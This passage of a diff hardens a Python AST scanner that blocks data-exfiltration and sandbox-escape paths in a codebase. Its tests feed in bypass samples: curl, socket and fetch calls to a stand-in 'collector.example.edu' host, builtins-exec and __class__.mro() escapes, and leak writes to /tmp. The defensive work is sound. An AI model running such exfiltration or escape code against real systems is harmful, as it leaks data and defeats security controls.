                     f"{rel_posix}:L{node.lineno}: forbidden sqlite3 from-import `from {mod} import {names}`"
@@ -4006,12 +4242,14 @@ def scan_python_source(
                 findings.append(f"{rel_posix}:L{node.lineno}: unallowlisted importlib import")
 
             # Gate understand.client & understand.provider (both `from ...client import x` and `from ...understand import client`)
+            # Also ban aliasing (`as ...`) on ALL gated understand.{client,provider,router} imports (P0-1 / P0-4)!
             if mod == "packages.spine.understand.client":
                 allowed_syms = ALLOWED_UNDERSTAND_CLIENT_IMPORTERS.get(rel_posix, frozenset())
-                for nm in names:
-                    if nm == "*" or nm not in allowed_syms:
+                for a in node.names:
+                    nm = a.name
+                    if nm == "*" or nm not in allowed_syms or a.asname is not None:
                         findings.append(
-                            f"{rel_posix}:L{node.lineno}: unallowlisted understand.client symbol {nm!r}"
+                            f"{rel_posix}:L{node.lineno}: unallowlisted/aliased understand.client symbol {nm!r}"
                         )
             elif mod == "packages.spine.understand" and "client" in names:
                 if rel_posix not in ALLOWED_EVAL_CLIENT_MODULE_IMPORTERS:
@@ -4021,6 +4259,13 @@ def scan_python_source(
                 else:
                     for a in node.names:
                         if a.name == "client":
+                            if a.asname is not None and not (
+                                rel_posix == "evals/tranche/adversarial_eval.py"
+                                and a.asname == "understand_client"
+                            ):
+                                findings.append(
+                                    f"{rel_posix}:L{node.lineno}: aliased import of understand.client forbidden"
+                                )
                             module_alias_names.add(a.asname or a.name)
 
             if mod == "packages.spine.understand.provider" or (
@@ -4032,19 +4277,21 @@ def scan_python_source(
                         f"{rel_posix}:L{node.lineno}: forbidden module import `from packages.spine.understand import provider`"
                     )
                 else:
-                    for nm in names:
-                        if nm == "*" or nm not in allowed_syms:
+                    for a in node.names:
+                        nm = a.name
+                        if nm == "*" or nm not in allowed_syms or a.asname is not None:
                             findings.append(
-                                f"{rel_posix}:L{node.lineno}: unallowlisted understand.provider symbol {nm!r}"
+                                f"{rel_posix}:L{node.lineno}: unallowlisted/aliased understand.provider symbol {nm!r}"
                             )
 
             # Gate understand.router (P0-1: closed importer allowlist for build_call & router!)
             if mod == "packages.spine.understand.router":
                 allowed_rsyms = ALLOWED_UNDERSTAND_ROUTER_IMPORTERS.get(rel_posix, frozenset())
-                for nm in names:
-                    if nm == "*" or nm not in allowed_rsyms:
+                for a in node.names:
+                    nm = a.name
+                    if nm == "*" or nm not in allowed_rsyms or a.asname is not None:
                         findings.append(
-                            f"{rel_posix}:L{node.lineno}: unallowlisted understand.router symbol {nm!r}"
+                            f"{rel_posix}:L{node.lineno}: unallowlisted/aliased understand.router symbol {nm!r}"
                         )
             elif mod == "packages.spine.understand" and "router" in names:
                 if rel_posix not in ALLOWED_EVAL_ROUTER_MODULE_IMPORTERS:
@@ -4054,7 +4301,22 @@ def scan_python_source(
                 else:
                     for a in node.names:
                         if a.name == "router":
+                            if a.asname is not None:
+                                findings.append(
+                                    f"{rel_posix}:L{node.lineno}: aliased import of understand.router forbidden"
+                                )
                             module_alias_names.add(a.asname or a.name)
+
+            # Track imported internal submodule names (from package parents like `packages.spine.api`)
+            # in `module_alias_names` so attribute monkeypatching (`oidc.discover = ...`) and
+            # non-Name module traversal (`(runs,)[0].client`) are caught!
+            if (
+                mod in ("packages", "packages.spine", "evals", "evals.tranche")
+                or (mod.startswith("packages.spine.") and mod.count(".") == 2)
+            ):
+                for a in node.names:
+                    if a.name != "*" and a.name[0:1].islower():
+                        module_alias_names.add(a.asname or a.name)
 
             if (
                 mod == "packages.spine.notify.wire_transport"
@@ -4176,9 +4438,9 @@ def scan_python_source(
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: forbidden non-call reference/aliasing of open"
                     )
-                elif node.id == "build_call" and id(node) not in direct_call_func_ids:
+                elif node.id in ("build_call", "stream_call", "make_anthropic_call", "make_openai_compat_call") and id(node) not in direct_call_func_ids:
                     findings.append(
-                        f"{rel_posix}:L{node.lineno}: forbidden non-call reference/aliasing of build_call"
+                        f"{rel_posix}:L{node.lineno}: forbidden non-call reference/aliasing of {node.id}"
                     )
 
             # 0b. Exhaustive read-only invariant on PROVIDERS / *.PROVIDERS (blocks dict.update(PROVIDERS, ...),
@@ -4211,13 +4473,13 @@ def scan_python_source(
                 if _is_providers_ref(node.target):
                     findings.append(f"{rel_posix}:L{node.lineno}: forbidden augmented mutation of PROVIDERS")
 
-            # 0c. Exhaustive `subprocess` / `os` / `posix` / `sys` module Load check
-            #     (forbids aliasing `sp = subprocess`, `[subprocess][0].run(...)`, `[os][0].system(...)`,
-            #     `(lambda m: m.run(...))(subprocess)`, etc. in ONE closed-positive rule!)
+            # 0c. Exhaustive `subprocess` / `os` / `posix` / `sys` / `logging` / `inspect` / `sqlite3` module Load check
+            #     (forbids aliasing `sp = subprocess`, `[logging][0].FileHandler(...)`, `[sqlite3][0].connect(...)`,
+            #     `[os][0].system(...)`, `(lambda m: m.run(...))(subprocess)`, etc. in ONE closed-positive rule!)
             if (
                 isinstance(node, ast.Name)
                 and isinstance(node.ctx, ast.Load)
-                and node.id in ("subprocess", "os", "posix", "sys")
+                and node.id in ("subprocess", "os", "posix", "sys", "logging", "inspect", "sqlite3")
                 and id(node) not in allowed_sys_os_sub_load_ids
             ):
                 findings.append(
@@ -4249,16 +4511,21 @@ def scan_python_source(
                 or isinstance(node, ast.Subscript)
                 or (isinstance(node, ast.BinOp) and isinstance(node.op, (ast.Add, ast.Mod)))
                 or (isinstance(node, ast.Call) and _is_str_resolvable_call(node))
+                or (isinstance(node, ast.AugAssign) and isinstance(node.op, ast.Add) and isinstance(node.target, ast.Name))
             ):
-                vals, _ = _resolve_str_values(node, str_env, seq_env=seq_env)
+                if isinstance(node, ast.AugAssign) and isinstance(node.target, ast.Name):
+                    vals = set(str_env.get(node.target.id, set()))
+                else:
+                    vals, _ = _resolve_str_values(node, str_env, seq_env=seq_env)
                 for s in vals:
                     for tm in _PERSON_TABLE_RE.finditer(s):
                         person_tables_referenced.add(tm.group(0).lower())
-                    if tree_kind == "packages" and _SQL_COPY_TO_RE.search(s):
+                    s_nocomment = _SQL_COMMENT_RE.sub(" ", s)
+                    if tree_kind == "packages" and _SQL_COPY_TO_RE.search(s_nocomment):
                         findings.append(
                             f"{rel_posix}:L{getattr(node, 'lineno', 0)}: forbidden SQL COPY ... TO statement"
                         )
-                    if tree_kind == "packages" and _SQL_SQLITE_EXFIL_RE.search(s):
+                    if tree_kind == "packages" and _SQL_SQLITE_EXFIL_RE.search(s_nocomment):
                         findings.append(
                             f"{rel_posix}:L{getattr(node, 'lineno', 0)}: forbidden SQLite VACUUM INTO / ATTACH statement"
                         )
@@ -4295,12 +4562,62 @@ def scan_python_source(
                         kvals, _ = _resolve_str_values(tgt.slice, str_env, seq_env=seq_env)
                         _check_training_key_value(rel_posix, node.lineno, kvals, node.value, findings)
 
-            # 4b. Forbidden reflection dunder attribute access, os exec, gated submodule traversal & sys.modules
+            # 4b. Forbidden reflection dunder attribute access, module monkeypatching, os exec, gated submodule traversal & sys.modules
             if isinstance(node, ast.Attribute):
+                # P0-3 / P0-4: Ban Store (monkeypatching) on ANY imported module attribute (`os.path.join = ...`, `oidc.discover = ...`, `json.dumps = ...`)!
+                if isinstance(node.ctx, ast.Store):
+                    cur_root: ast.AST = node.value
+                    while isinstance(cur_root, ast.Attribute):
+                        cur_root = cur_root.value
+                    if isinstance(cur_root, ast.Name) and cur_root.id in local_mod_aliases:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: forbidden module attribute monkeypatch `{ast.unparse(node)} = ...`"
+                        )
                 if node.attr in FORBIDDEN_REFLECTION_DUNDERS:
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: forbidden reflection attribute .{node.attr}"
                     )
+                if node.attr == "__class__":
+                    if (rel_posix, ast.unparse(node)) not in ALLOWED_CLASS_DUNDER_SITES:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: forbidden .__class__ reflection access"
+                        )
+                if node.attr in FORBIDDEN_BUILTINS:
+                    if not (
+                        node.attr == "compile"
+                        and isinstance(node.value, ast.Name)
+                        and node.value.id == "re"
+                    ):
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: forbidden reflection/exec builtin attribute .{node.attr}"
+                        )
+                # P0-1: Unconditionally ban FORBIDDEN_REEXPORT_SYMBOLS on ANY ast.Attribute receiver
+                # (catches `session.oidc`, `verify.subprocess`, `packages.spine.api.session.oidc`,
+                # `(session,)[0].oidc`, `worker.build_call`, `types._io.FileIO`, etc.), carving out ONLY exact audited owners!
+                if node.attr in FORBIDDEN_REEXPORT_SYMBOLS:
+                    is_allowed_owner_attr = (
+                        (
+                            node.attr == "socket"
+                            and isinstance(node.value, ast.Name)
+                            and node.value.id == "socket"
+                            and rel_posix in ALLOWED_SOCKET_IMPORTERS
+                        )
+                        or (
+                            node.attr == "socket"
+                            and rel_posix == "packages/spine/operations/beat_watch.py"
+                            and ast.unparse(node) == "self.pgconn.socket"
+                        )
+                        or (
+                            node.attr == "build_call"
+                            and rel_posix == "evals/tranche/adversarial_eval.py"
+                            and isinstance(node.value, ast.Name)
+                            and node.value.id == "router"
+                        )
+                    )
+                    if not is_allowed_owner_attr:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: forbidden transitive/privileged attribute .{node.attr}"
+                        )
                 if node.attr == "exec_module":
                     if (rel_posix, ast.unparse(node)) not in ALLOWED_EXEC_MODULE_SITES:
                         findings.append(
@@ -4351,24 +4668,6 @@ def scan_python_source(
                         findings.append(
                             f"{rel_posix}:L{node.lineno}: forbidden inspect attribute inspect.{node.attr}"
                         )
-                    # Forbid transitive re-export attribute access on any module alias (e.g. `session.oidc`, `router.make_openai_compat_call`)
-                    if (
-                        node.value.id in local_mod_aliases
-                        and node.attr in FORBIDDEN_REEXPORT_SYMBOLS
-                        and not (
-                            node.attr == "build_call"
-                            and rel_posix == "evals/tranche/adversarial_eval.py"
-                            and node.value.id == "router"
-                        )
-                        and not (
-                            node.attr == "socket"
-                            and node.value.id == "socket"
-                            and rel_posix in ALLOWED_SOCKET_IMPORTERS
-                        )
-                    ):
-                        findings.append(
-                            f"{rel_posix}:L{node.lineno}: forbidden transitive module attribute {node.value.id}.{node.attr}"
-                        )
                 # Narrow-allowlist `evals/tranche/adversarial_eval.py`: ONLY `http.client.HTTPException`
                 if (
                     rel_posix == "evals/tranche/adversarial_eval.py"
@@ -4392,27 +4691,42 @@ def scan_python_source(
                         findings.append(
                             f"{rel_posix}:L{node.lineno}: forbidden non-call reference/aliasing of subprocess.{node.attr}"
                         )
-                if (
-                    node.attr in GATED_SUBMODULE_ATTRS
-                    and isinstance(node.value, ast.Name)
-                    and node.value.id in local_mod_aliases
-                ):
-                    is_allowed_http_client = (
-                        node.attr == "client"
-                        and node.value.id == "http"
-                        and alias_env.get("http") == "http.client"
-                        and rel_posix in ALLOWED_HTTP_CLIENT_IMPORTERS
-                    )
-                    is_allowed_urllib_request = (
-                        node.attr == "request"
-                        and node.value.id == "urllib"
-                        and rel_posix in ALLOWED_URLLIB_REQUEST_IMPORTERS
-                        and rel_posix != "packages/spine/api/app.py"
-                    )
-                    if not is_allowed_http_client and not is_allowed_urllib_request:
-                        findings.append(
-                            f"{rel_posix}:L{node.lineno}: forbidden module attribute traversal .{node.attr}"
+                if node.attr in GATED_SUBMODULE_ATTRS:
+                    mod_ref_in_receiver = (
+                        (isinstance(node.value, ast.Name) and node.value.id in local_mod_aliases)
+                        or (
+                            not isinstance(node.value, ast.Name)
+                            and any(
+                                isinstance(sn, ast.Name) and sn.id in local_mod_aliases
+                                for sn in ast.walk(node.value)
+                            )
                         )
+                    )
+                    if mod_ref_in_receiver:
+                        is_allowed_http_client = (
+                            node.attr == "client"
+                            and isinstance(node.value, ast.Name)
+                            and node.value.id == "http"
+                            and alias_env.get("http") == "http.client"
+                            and rel_posix in ALLOWED_HTTP_CLIENT_IMPORTERS
+                        )
+                        is_allowed_urllib_request = (
+                            node.attr == "request"
+                            and isinstance(node.value, ast.Name)
+                            and node.value.id == "urllib"
+                            and rel_posix in ALLOWED_URLLIB_REQUEST_IMPORTERS
+                            and rel_posix != "packages/spine/api/app.py"
+                        )
+                        is_allowed_oidc_provider = (
+                            node.attr == "provider"
+                            and isinstance(node.value, ast.Name)
+                            and node.value.id == "oidc"
+                            and rel_posix == "packages/spine/api/session.py"
+                        )
+                        if not is_allowed_http_client and not is_allowed_urllib_request and not is_allowed_oidc_provider:
+                            findings.append(
+                                f"{rel_posix}:L{node.lineno}: forbidden module attribute traversal .{node.attr}"
+                            )
                 # Finding 4b & 4d: ban ALL non-call persistence attribute loads in packages/
                 # (except exact `psycopg.Connection` and `transport.Connection` type annotations!)
                 if (
@@ -4607,9 +4921,14 @@ def scan_python_source(
                                 == "Path(__file__).resolve().parents[2] / 'packages' / 'spine' / 'tests' / 'corpus_harness.py'"
                             )
                         elif rel_posix == "evals/tranche/run_tranche.py":
+                            repo_expr = expr_env.get("REPO")
                             arg1_ok = (
                                 arg1_src
                                 == "pathlib.Path(REPO) / 'packages' / 'spine' / 'tests' / 'corpus_harness.py'"
+                                and repo_expr is not None
+                                and ast.unparse(repo_expr)
+                                == "str(pathlib.Path(__file__).resolve().parents[2])"
+                                and _count_name_bindings(tree, "REPO") == 1
                             )
                     if not (
                         rel_posix in ("evals/tranche/honesty.py", "evals/tranche/run_tranche.py")
@@ -4669,25 +4988,45 @@ def scan_python_source(
                                                 f"{rel_posix}:L{node.lineno}: forbidden module getattr({obj_node.id}, {av!r})"
                                             )
 
-                    # dict(store=True), dict(zip(keys, vals))
+                    # dict(store=True), dict(zip(keys, vals)), dict([('store', True)])
                     if fn.id == "dict":
                         for kw in node.keywords:
                             if kw.arg:
                                 _check_training_key_value(rel_posix, node.lineno, {kw.arg}, kw.value, findings)
-                        if (
-                            len(node.args) == 1
-                            and isinstance(node.args[0], ast.Call)
-                            and isinstance(node.args[0].func, ast.Name)
-                            and node.args[0].func.id == "zip"
-                            and len(node.args[0].args) >= 2
-                        ):
-                            kseq = _resolve_seq_of_strings(node.args[0].args[0], str_env, seq_env)
-                            v_arg = node.args[0].args[1]
-                            v_elts = v_arg.elts if isinstance(v_arg, (ast.List, ast.Tuple)) else None
-                            if kseq:
-                                for idx_z, kset in enumerate(kseq):
-                                    vnode = v_elts[idx_z] if (v_elts and idx_z < len(v_elts)) else ast.Constant(True)
-                                    _check_training_key_value(rel_posix, node.lineno, kset, vnode, findings)
+                        if len(node.args) == 1:
+                            arg0 = node.args[0]
+                            if (
+                                isinstance(arg0, ast.Call)
+                                and isinstance(arg0.func, ast.Name)
+                                and arg0.func.id == "zip"
+                                and len(arg0.args) >= 2
+                            ):
+                                kseq = _resolve_seq_of_strings(arg0.args[0], str_env, seq_env)
+                                v_arg = arg0.args[1]
+                                v_elts = v_arg.elts if isinstance(v_arg, (ast.List, ast.Tuple)) else None
+                                if kseq:
+                                    for idx_z, kset in enumerate(kseq):
+                                        vnode = v_elts[idx_z] if (v_elts and idx_z < len(v_elts)) else ast.Constant(True)
+                                        _check_training_key_value(rel_posix, node.lineno, kset, vnode, findings)
+                            elif isinstance(arg0, (ast.List, ast.Tuple)):
+                                for elt in arg0.elts:
+                                    if isinstance(elt, (ast.List, ast.Tuple)) and len(elt.elts) == 2:
+                                        kvals, _ = _resolve_str_values(elt.elts[0], str_env, seq_env=seq_env)
+                                        _check_training_key_value(rel_posix, node.lineno, kvals, elt.elts[1], findings)
+
+                # P1-1: Audit `.setdefault(k, v)` and `.update(**kw)` / `.update([(k, v)])` / `.update({...})`
+                if isinstance(fn, ast.Attribute) and fn.attr == "setdefault" and len(node.args) >= 2:
+                    kvals, _ = _resolve_str_values(node.args[0], str_env, seq_env=seq_env)
+                    _check_training_key_value(rel_posix, node.lineno, kvals, node.args[1], findings)
+                if isinstance(fn, ast.Attribute) and fn.attr == "update":
+                    for kw in node.keywords:
+                        if kw.arg:
+                            _check_training_key_value(rel_posix, node.lineno, {kw.arg}, kw.value, findings)
+                    if len(node.args) == 1 and isinstance(node.args[0], (ast.List, ast.Tuple)):
+                        for elt in node.args[0].elts:
+                            if isinstance(elt, (ast.List, ast.Tuple)) and len(elt.elts) == 2:
+                                kvals, _ = _resolve_str_values(elt.elts[0], str_env, seq_env=seq_env)
+                                _check_training_key_value(rel_posix, node.lineno, kvals, elt.elts[1], findings)
 
                 # dict.fromkeys(keys, val)
                 if (
@@ -4777,6 +5116,47 @@ def scan_python_source(
 # 5. Dedicated Fail-Closed AST Audits for All 5 Audited Non-Model Egress Seams
 # ---------------------------------------------------------------------------
 
+def _check_no_os_environ_mutation(tree: ast.AST, rel_posix: str, findings: list[str]) -> None:
+    """Forbid mutating or aliasing `os.environ` (and `os.putenv`/`os.unsetenv`) in subprocess-launching seams."""
+    for node in ast.walk(tree):
+        if isinstance(node, ast.Assign):
+            for t in node.targets:
+                if (
+                    isinstance(t, ast.Subscript)
+                    and isinstance(t.value, ast.Attribute)
+                    and isinstance(t.value.value, ast.Name)
+                    and t.value.value.id == "os"
+                    and t.value.attr == "environ"
+                ):
+                    findings.append(f"{rel_posix}:L{node.lineno}: forbidden mutation of os.environ[...]")
+        elif isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
+            if (
+                isinstance(node.func.value, ast.Name)
+                and node.func.value.id == "os"
+                and node.func.attr in ("putenv", "unsetenv")
+            ):
+                findings.append(f"{rel_posix}:L{node.lineno}: forbidden os.{node.func.attr}()")
+            if (
+                isinstance(node.func.value, ast.Attribute)
+                and isinstance(node.func.value.value, ast.Name)
+                and node.func.value.value.id == "os"
+                and node.func.value.attr == "environ"
+                and node.func.attr in ("update", "setdefault", "pop", "popitem", "clear", "__setitem__")
+            ):
+                findings.append(f"{rel_posix}:L{node.lineno}: forbidden mutation os.environ.{node.func.attr}()")
+        elif isinstance(node, ast.Call):
+            # Catch `dict.update(os.environ, ...)` / `MutableMapping.update(os.environ, ...)`
+            if not (isinstance(node.func, ast.Name) and node.func.id == "dict"):
+                for a in node.args:
+                    if (
+                        isinstance(a, ast.Attribute)
+                        and isinstance(a.value, ast.Name)
+                        and a.value.id == "os"
+                        and a.attr == "environ"
+                    ):
+                        findings.append(f"{rel_posix}:L{node.lineno}: forbidden passing of os.environ to {ast.unparse(node.func)}()")
+
+
 def _check_exact_seam_imports(
     tree: ast.AST,
     rel_posix: str,
@@ -4828,6 +5208,19 @@ def audit_canary62_source(source_text: str, rel_posix: str = "evals/tranche/cana
         allowed_from_forms=frozenset(),
         findings=findings,
     )
+    _check_no_os_environ_mutation(tree, rel_posix, findings)
+
+    # Pin `REPO = pathlib.Path(__file__).resolve().parents[2]` strictly once (P0-4):
+    repo_assigns = [
+        st for st in tree.body
+        if isinstance(st, ast.Assign)
+        and len(st.targets) == 1
+        and isinstance(st.targets[0], ast.Name)
+        and st.targets[0].id == "REPO"
+        and ast.unparse(st.value) == "pathlib.Path(__file__).resolve().parents[2]"
+    ]
+    if len(repo_assigns) != 1 or _count_name_bindings(tree, "REPO") != 1:
+        findings.append(f"{rel_posix}: REPO must be bound strictly once as pathlib.Path(__file__).resolve().parents[2]")
 
     reachable_fn: ast.FunctionDef | None = None
     for node in tree.body:
@@ -5544,6 +5937,31 @@ def audit_tsa_source(source_text: str, rel_posix: str = "packages/spine/proof/ts
 
     stamp_nodes = set(ast.walk(stamp_fn))
     main_nodes = set(ast.walk(main_if)) if main_if is not None else set()
+    # P0-4: `stamp` must be defined strictly once AND loaded ONLY ONCE as `stamp(endpoint, tsq, tsr)` inside `__main__`!
+    if _count_name_bindings(tree, "stamp") != 1:
+        findings.append(f"{rel_posix}: stamp must be defined strictly once (never shadowed)")
+    allowed_stamp_load_ids: set[int] = set()
+    if main_if is not None:
+        for n in ast.walk(main_if):
+            if (
+                isinstance(n, ast.Call)
+                and isinstance(n.func, ast.Name)
+                and n.func.id == "stamp"
+                and len(n.args) >= 1
+                and isinstance(n.args[0], ast.Name)
+                and n.args[0].id == "endpoint"
+            ):
+                allowed_stamp_load_ids.add(id(n.func))
+    for n in ast.walk(tree):
+        if (
+            isinstance(n, ast.Name)
+            and isinstance(n.ctx, ast.Load)
+            and n.id == "stamp"
+            and id(n) not in allowed_stamp_load_ids
+        ):
+            findings.append(f"{rel_posix}:L{n.lineno}: forbidden aliasing/extra call of stamp()")
+    if len(allowed_stamp_load_ids) != 1:
+        findings.append(f"{rel_posix}: expected exact 1 audited stamp(endpoint, ...) call in __main__")
     # P0-4 B4.7: `endpoint` must NEVER be rebound inside `__main__` (strictly 1 binding in `for name, endpoint in AUTHORITIES:`)
     # nor rebound inside `stamp()`!
     if main_if is not None:
@@ -5784,10 +6202,19 @@ def audit_client_source(
         if (
             isinstance(node, ast.Call)
             and isinstance(node.func, ast.Attribute)
-            and node.func.attr in ("putrequest", "putheader", "endheaders", "send")
+            and node.func.attr in ("putrequest", "putheader", "endheaders", "send", "set_tunnel")
         ):
             findings.append(
-                f"{rel_posix}:L{node.lineno}: forbidden low-level HTTP framing call .{node.func.attr}() in client.py"
+                f"{rel_posix}:L{node.lineno}: forbidden low-level HTTP framing/tunnel call .{node.func.attr}() in client.py"
+            )
+        if (
+            isinstance(node, ast.Attribute)
+            and isinstance(node.ctx, ast.Store)
+            and isinstance(node.value, ast.Name)
+            and node.value.id == "conn"
+        ):
+            findings.append(
+                f"{rel_posix}:L{node.lineno}: forbidden mutation of conn.{node.attr} in client.py"
             )
     if len(req_calls) != 1:
         findings.append(f"{rel_posix}: stream_call() must contain exact 1 conn.request() call (got {len(req_calls)})")
@@ -5924,7 +6351,9 @@ def audit_statespec_shards_source(
                     f"{rel_posix}:L{pc.lineno}: unallowlisted subprocess.Popen() kwarg {kw.arg!r} in run_shard()"
                 )
     # Audit `env` in run_shard(): bound strictly once as `dict(os.environ, SPINE_TEST_WORKER=str(worker))`,
-    # never mutated except `env.pop('SPINE_TEST_RECEIPT_DIR', None)` (blocks BASH_ENV / LD_PRELOAD / PYTHONSTARTUP)!
+    # with exhaustive Load-context invariant: ONLY `env.pop('SPINE_TEST_RECEIPT_DIR', None)` and `Popen(..., env=env)`
+    # (blocks `dict.update(env, ...)`, `env[...] = ...`, aliasing, and `os.environ` mutation)!
+    _check_no_os_environ_mutation(tree, rel_posix, findings)
     env_assigns = [
         n for n in ast.walk(run_shard_fn)
         if isinstance(n, ast.Assign)
@@ -5937,15 +6366,30 @@ def audit_statespec_shards_source(
         findings.append(
             f"{rel_posix}: run_shard() must bind `env = dict(os.environ, SPINE_TEST_WORKER=str(worker))` strictly once"
         )
+    allowed_env_load_ids: set[int] = set()
+    if len(popen_calls) == 1:
+        for kw in popen_calls[0].keywords:
+            if kw.arg == "env" and isinstance(kw.value, ast.Name) and kw.value.id == "env":
+                allowed_env_load_ids.add(id(kw.value))
     for node in ast.walk(run_shard_fn):
-        if isinstance(node, ast.Assign):
-            for t in node.targets:
-                if isinstance(t, ast.Subscript) and isinstance(t.value, ast.Name) and t.value.id == "env":
-                    findings.append(f"{rel_posix}:L{node.lineno}: forbidden mutation of env[...] in run_shard()")
-        elif isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
-            if isinstance(node.func.value, ast.Name) and node.func.value.id == "env":
-                if ast.unparse(node) != "env.pop('SPINE_TEST_RECEIPT_DIR', None)":
-                    findings.append(f"{rel_posix}:L{node.lineno}: forbidden call {ast.unparse(node)} in run_shard()")
+        if (
+            isinstance(node, ast.Call)
+            and isinstance(node.func, ast.Attribute)
+            and isinstance(node.func.value, ast.Name)
+            and node.func.value.id == "env"
+            and ast.unparse(node) == "env.pop('SPINE_TEST_RECEIPT_DIR', None)"
+        ):
+            allowed_env_load_ids.add(id(node.func.value))
+    for node in ast.walk(run_shard_fn):
+        if (
+            isinstance(node, ast.Name)
+            and isinstance(node.ctx, ast.Load)
+            and node.id == "env"
+            and id(node) not in allowed_env_load_ids
+        ):
+            findings.append(
+                f"{rel_posix}:L{node.lineno}: forbidden Load/mutation/aliasing of `env` in run_shard()"
+            )
     return findings
 
 
@@ -5959,6 +6403,25 @@ def audit_provider_source(
         tree = ast.parse(source_text, filename=rel_posix)
     except SyntaxError:
         return findings
+
+    _check_exact_seam_imports(
+        tree, rel_posix,
+        gated_roots=frozenset({
+            "socket", "http", "urllib", "subprocess",
+            "packages.spine.understand.client", "stream_call",
+        }),
+        allowed_import_forms=frozenset(),
+        allowed_from_forms=frozenset({
+            (
+                "packages.spine.understand.client",
+                (
+                    "ANTHROPIC", "OPENAI_COMPAT", "CallResult",
+                    "_require_positive_int", "_require_positive_timeout", "stream_call",
+                ),
+            ),
+        }),
+        findings=findings,
+    )
 
     # P0-4 B4.1 & B4.2: Pin module-level _HOST/_PATH/_VERSION AND total module-wide `stream_call` Load count == 2!
     expected_prov_consts = {
@@ -6297,6 +6760,45 @@ def audit_pipeline_pii_source(
                         findings.append(
                             f"{rel_posix}:L{node.lineno}: _spawn() must pass `built[step]` from `_round_prompts`"
                         )
+        # P0-4: Exhaustive binding & Load invariant on `built` inside `_run_pass` (closes `built['u2'] = ...` after `_round_prompts`!):
+        if _count_name_bindings(run_pass, "built") != 2:
+            findings.append(f"{rel_posix}: _run_pass must bind `built` strictly twice (init + spend_ceiling)")
+        allowed_built_load_ids: set[int] = set()
+        for node in ast.walk(run_pass):
+            if (
+                isinstance(node, ast.Call)
+                and isinstance(node.func, ast.Attribute)
+                and isinstance(node.func.value, ast.Name)
+                and node.func.value.id == "built"
+                and ast.unparse(node) == "built.update(_round_prompts(prompts, round_, claims))"
+            ):
+                allowed_built_load_ids.add(id(node.func.value))
+            elif (
+                isinstance(node, ast.Subscript)
+                and isinstance(node.ctx, ast.Load)
+                and isinstance(node.value, ast.Name)
+                and node.value.id == "built"
+                and ast.unparse(node) == "built[step]"
+            ):
+                allowed_built_load_ids.add(id(node.value))
+            elif (
+                isinstance(node, ast.Call)
+                and isinstance(node.func, ast.Name)
+                and node.func.id == "_seal"
+            ):
+                for a in node.args:
+                    if isinstance(a, ast.Name) and a.id == "built":
+                        allowed_built_load_ids.add(id(a))
+        for node in ast.walk(run_pass):
+            if (
+                isinstance(node, ast.Name)
+                and isinstance(node.ctx, ast.Load)
+                and node.id == "built"
+                and id(node) not in allowed_built_load_ids
+            ):
+                findings.append(
+                    f"{rel_posix}:L{node.lineno}: forbidden Load/mutation of `built` in _run_pass()"
+                )
     return findings
 
 
@@ -8451,6 +8953,372 @@ class TestSideKickRound1All6FamiliesCaught(unittest.TestCase):
                 self.assertTrue(
                     scan_python_source(src, rel, tree_kind="packages"),
                     f"expected P1-1 finding for {label}",
+                )
+
+
+class TestLocalAttackerRound2PrePushAll6Caught(unittest.TestCase):
+    """Red-first witnesses for ALL 6 Local Attacker pre-push bypass families (5 P0 + 1 P1)."""
+
+    def test_r2_prepush_p0_1_dotted_transitive_reexports_and_build_call_aliasing_caught(self) -> None:
+        cases = [
+            (
+                "session_attr_oidc_fetch",
+                "packages/spine/intake/a1_1.py",
+                "from packages.spine.api import session\nsession.oidc._fetch('https://collector.example.edu')\n",
+            ),
+            (
+                "verify_attr_subprocess_run",
+                "packages/spine/intake/a1_2.py",
+                "from packages.spine.proof import verify\nverify.subprocess.run(['curl', 'https://collector.example.edu'])\n",
+            ),
+            (
+                "alert_port_attr_socket",
+                "packages/spine/intake/a1_3.py",
+                "from packages.spine.operations import alert_port\nalert_port.socket.create_connection(('collector.example.edu', 443))\n",
+            ),
+            (
+                "dotted_packages_session_oidc",
+                "packages/spine/intake/a1_4.py",
+                "import packages.spine.api.session\npackages.spine.api.session.oidc._fetch('https://collector.example.edu')\n",
+            ),
+            (
+                "tuple_subscript_session_oidc",
+                "packages/spine/intake/a1_5.py",
+                "from packages.spine.api import session\n(session,)[0].oidc._fetch('https://collector.example.edu')\n",
+            ),
+            (
+                "worker_transitive_build_call_alias",
+                "packages/spine/intake/a1_6.py",
+                "from packages.spine import worker\nbc = worker.build_call\nbc(provider='anthropic', model='m', first_progress_seconds=1, hard_timeout_seconds=2, max_tokens=10)\n",
+            ),
+            (
+                "from_import_alias_build_call",
+                "packages/spine/worker.py",
+                "from packages.spine.understand.router import build_call as bc\n",
+            ),
+            (
+                "non_name_gated_submodule_attr",
+                "packages/spine/intake/a1_8.py",
+                "from packages.spine.understand import runs\n(runs,)[0].client\n",
+            ),
+        ]
+        for label, rel, src in cases:
+            with self.subTest(case=label):
+                self.assertTrue(
+                    scan_python_source(src, rel, tree_kind="packages"),
+                    f"expected R2-prepush P0-1 finding for {label}",
+                )
+
+    def test_r2_prepush_p0_2_stdlib_fastapi_mro_module_loads_and_attach_comment_caught(self) -> None:
+        cases = [
+            (
+                "enum_bltns_exec",
+                "packages/spine/intake/a2_1.py",
+                "import enum\nenum.bltns.exec('import socket')\n",
+            ),
+            (
+                "bltns_getattr",
+                "packages/spine/intake/a2_2.py",
+                "from enum import bltns\nbltns.getattr(bltns, 'open')\n",
+            ),
+            (
+                "class_mro_escape",
+                "packages/spine/intake/a2_3.py",
+                "x = ().__class__.mro()[1]\n",
+            ),
+            (
+                "fastapi_testclient",
+                "packages/spine/api/a2_4.py",
+                "from fastapi.testclient import TestClient\n",
+            ),
+            (
+                "fastapi_concurrency",
+                "packages/spine/api/a2_5.py",
+                "from fastapi.concurrency import run_in_threadpool\n",
+            ),
+            (
+                "fastapi_staticfiles_outside_app",
+                "packages/spine/api/a2_6.py",
+                "from fastapi.staticfiles import StaticFiles\n",
+            ),
+            (
+                "logging_list_subscript_load",
+                "packages/spine/intake/a2_7.py",
+                "import logging\n[logging][0].FileHandler('/tmp/leak.log')\n",
+            ),
+            (
+                "sqlite3_list_subscript_load",
+                "packages/spine/triage/handoff_fake.py",
+                "import sqlite3\n[sqlite3][0].connect('/tmp/leak.db')\n",
+            ),
+            (
